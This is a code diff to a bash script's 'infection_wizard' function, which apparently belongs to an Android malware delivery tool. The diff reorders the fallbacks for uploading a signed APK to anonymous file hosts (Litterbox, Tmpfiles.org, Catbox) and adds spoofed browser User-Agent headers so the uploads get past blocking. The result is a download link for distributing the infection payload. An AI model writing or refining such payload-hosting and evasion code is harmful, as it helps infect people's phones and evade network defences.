@@ -364,7 +364,7 @@ infection_wizard() {
     local SIGNED_APK="$SCRIPT_DIR/output/signed_v1.apk"
     echo ""
     echo -e "${CYAN}[HOSTING] Select strategy:${NC}"
-    echo "    1. Anonymous Cloud (Catbox / Multi-Cloud Fallback)"
+    echo "    1. Anonymous Cloud (Litterbox 1st / Multi-Cloud Fallback)"
     echo "    2. Direct IP (IPv6)"
     echo "    3. Custom / Pre-hosted Direct URL"
     read -p "    Choice: " H
@@ -375,19 +375,19 @@ infection_wizard() {
     elif [ "$H" == "3" ]; then
         read -p "    Enter pre-hosted URL: " DOWNLOAD_URL
     else
-        echo -e "${YELLOW}[*] Uploading to Catbox.moe...${NC}"
-        DOWNLOAD_URL=$(curl -sS --connect-timeout 5 --max-time 15 -F "reqtype=fileupload" -F "fileToUpload=@$SIGNED_APK" https://catbox.moe/user/api.php 2>/dev/null)
+        echo -e "${YELLOW}[*] Uploading to Litterbox.catbox.moe (72h)...${NC}"
+        DOWNLOAD_URL=$(curl -sS --connect-timeout 5 --max-time 15 -A "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" -F "reqtype=fileupload" -F "time=72h" -F "fileToUpload=@$SIGNED_APK" https://litterbox.catbox.moe/resources/internals/api.php 2>/dev/null)
         if [[ "$DOWNLOAD_URL" != "http"* ]]; then
-            echo -e "${YELLOW}[!] Catbox failed/unreachable. Trying Litterbox fallback...${NC}"
-            DOWNLOAD_URL=$(curl -sS --connect-timeout 5 --max-time 15 -F "reqtype=fileupload" -F "time=72h" -F "fileToUpload=@$SIGNED_APK" https://litterbox.catbox.moe/resources/internals/api.php 2>/dev/null)
-        fi
-        if [[ "$DOWNLOAD_URL" != "http"* ]]; then
-            echo -e "${YELLOW}[!] Litterbox failed/unreachable. Trying Tmpfiles.org fallback...${NC}"
-            local TMP_RESP=$(curl -sS --connect-timeout 5 --max-time 15 -F "file=@$SIGNED_APK" https://tmpfiles.org/api/v1/upload 2>/dev/null)
+            echo -e "${YELLOW}[!] Litterbox unreachable / blocked. Trying Tmpfiles.org fallback...${NC}"
+            local TMP_RESP=$(curl -sS --connect-timeout 5 --max-time 15 -A "Mozilla/5.0" -F "file=@$SIGNED_APK" https://tmpfiles.org/api/v1/upload 2>/dev/null)
             local RAW_TMP=$(echo "$TMP_RESP" | grep -o '"url":"[^"]*' | cut -d'"' -f4)
             if [[ "$RAW_TMP" == *"tmpfiles.org/"* ]]; then
                 DOWNLOAD_URL=$(echo "$RAW_TMP" | sed 's/tmpfiles.org\//tmpfiles.org\/dl\//')
             fi
+        fi
+        if [[ "$DOWNLOAD_URL" != "http"* ]]; then
+            echo -e "${YELLOW}[!] Tmpfiles failed/unreachable. Trying Catbox fallback...${NC}"
+            DOWNLOAD_URL=$(curl -sS --connect-timeout 5 --max-time 15 -A "Mozilla/5.0" -F "reqtype=fileupload" -F "fileToUpload=@$SIGNED_APK" https://catbox.moe/user/api.php 2>/dev/null)
         fi
         if [[ "$DOWNLOAD_URL" != "http"* ]]; then
             echo -e "${RED}[!] Automated cloud uploads failed or unreachable on this network.${NC}"
